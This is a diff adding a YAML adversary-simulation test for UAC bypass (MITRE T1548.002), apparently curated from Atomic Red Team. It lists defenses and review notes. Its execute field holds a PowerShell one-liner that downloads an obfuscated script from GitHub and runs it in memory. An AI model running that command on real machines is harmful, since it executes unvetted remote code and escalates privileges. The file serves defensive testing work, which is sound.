@@ -1,0 +1,56 @@
+# Curated from Atomic Red Team. Promote with: simtest promote <test-id>
+attack_technique: T1548.002
+display_name: 'Abuse Elevation Control Mechanism: Bypass User Account Control'
+tactics:
+  - privilege-escalation
+description: |
+  Adversaries bypass User Account Control (UAC) to run code with administrator rights without a consent prompt. Most bypasses abuse Windows programs that elevate automatically (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset, scheduled tasks such as SilentCleanup) by first planting a command in a per-user registry location those programs read. Others weaken UAC itself by changing its policy values.
+
+  Microsoft fixes individual bypasses over time, so which ones still work depends on the Windows build; a failed bypass here usually means that path is closed on the test host.
+defenses:
+  - Setting UAC to 'Always notify', which stops most auto-elevation bypasses.
+  - Running users as standard users rather than local administrators; UAC bypasses only help members of Administrators.
+  - Monitoring HKCU\Software\Classes hijacks (ms-settings, mscfile, Folder) and UAC policy values.
+tests:
+  - id: f24dfb50-b6e6-4b15-b4dd-7c7c35fb5b5e
+    name: WinPwn - UAC Bypass DccwBypassUAC technique
+    description: UAC Bypass DccwBypassUAC technique via function of WinPwn
+    source:
+      type: art
+      art_guid: 2b61977b-ae2d-4ae4-89cb-5c36c89586be
+      art_name: WinPwn - UAC Bypass DccwBypassUAC technique
+      changes: ''
+    platforms:
+      - windows
+    privilege: user
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/dccuac.ps1')
+    success_criteria: ''
+    cleanup:
+      shell: powershell
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: ''
+      false_positives: ''
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+    review:
+      - 'BLOCKED: read dccuac.ps1 (S3cur3Th1sSh1t/Creds, master branch, obfuscated) before porting; ART only downloads
+        it into memory and its behaviour and clean-up are unknown. Fetching it needs approval.'
+      - Set safety labels deliberately; the imported values are conservative guesses.
+      - Write success_criteria and make execute exit non-zero when it is not met.
+      - Write analyst_notes (triage and false_positives).
+      - Describe how this test differs from ART in source.changes, or write 'None'.
+      - Run it in a lab and record a validation before relying on it.
+      - 'Downloads https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/dccuac.ps1: move it
+        to deps/manifest.yaml with a pinned sha256 and use #{tool:...}.'
+      - 'Runs remote code in memory: stage the script through deps/manifest.yaml instead.'
+      - 'ART has no cleanup: add one, or confirm the test leaves nothing behind.'
